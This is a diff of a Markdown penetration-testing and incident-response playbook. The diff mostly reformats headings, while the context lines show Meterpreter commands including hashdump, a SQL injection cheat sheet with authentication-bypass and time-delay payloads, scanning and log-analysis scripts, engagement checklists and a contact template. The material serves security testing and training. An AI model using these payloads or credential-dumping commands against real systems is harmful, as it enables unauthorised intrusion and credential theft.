 search cve:2017         # Search exploits
@@ -1500,7 +1505,7 @@ screenshot              # Take screenshot
 hashdump                # Dump hashes
 ```
 
-## SQL Injection Quick Reference
+### SQL Injection Quick Reference
 ```sql
 # Authentication Bypass
 ' OR '1'='1'--
@@ -1521,11 +1526,10 @@ admin'--
 '; WAITFOR DELAY '00:00:05'--
 ```
 
----
+<a id="automation-scripts"></a>
+## 💻 Automation Scripts
 
-# Automation Scripts
-
-## Network Scanner Script
+### Network Scanner Script
 ```bash
 #!/bin/bash
 # Quick network scanner
@@ -1554,7 +1558,7 @@ echo "    - service_scan.txt"
 echo "    - vuln_scan.txt"
 ```
 
-## Log Analysis Script
+### Log Analysis Script
 ```bash
 #!/bin/bash
 # Failed SSH login analysis
@@ -1575,11 +1579,10 @@ echo "[*] Last 100 failed SSH logins:"
 grep "Failed password" $LOG_FILE | tail -n 100
 ```
 
----
+<a id="checklist-templates"></a>
+## ☑️ Checklist Templates
 
-# Checklist Templates
-
-## Pre-Engagement Checklist
+### Pre-Engagement Checklist
 ```
 □ Scope of work defined
 □ Authorization letter signed
@@ -1593,7 +1596,7 @@ grep "Failed password" $LOG_FILE | tail -n 100
 □ Kickoff meeting scheduled
 ```
 
-## Post-Test Checklist
+### Post-Test Checklist
 ```
 □ All access removed
 □ Testing tools removed from systems
@@ -1607,11 +1610,10 @@ grep "Failed password" $LOG_FILE | tail -n 100
 □ Follow-up retest scheduled (if needed)
 ```
 
----
+<a id="emergency-response-contacts"></a>
+## 🚨 Emergency Response Contacts
 
-# Emergency Response Contacts
-
-## Incident Response Team Template
+### Incident Response Team Template
 ```
 Primary Contact:
 Name: _______________
@@ -1642,8 +1644,10 @@ Law Enforcement Contact: _______________
 ---
 
 *These playbooks should be customized for your specific environment and regularly updated based on lessons learned and evolving threats.*
+
 <a id="related-files"></a>
 ## 📎 See Also
+
 - [README.md](README.md) - PlayBooks section index
 - [GitHub Security Playbooks & DevSecOps Resources](./GitHubPlaybooks.md)
 
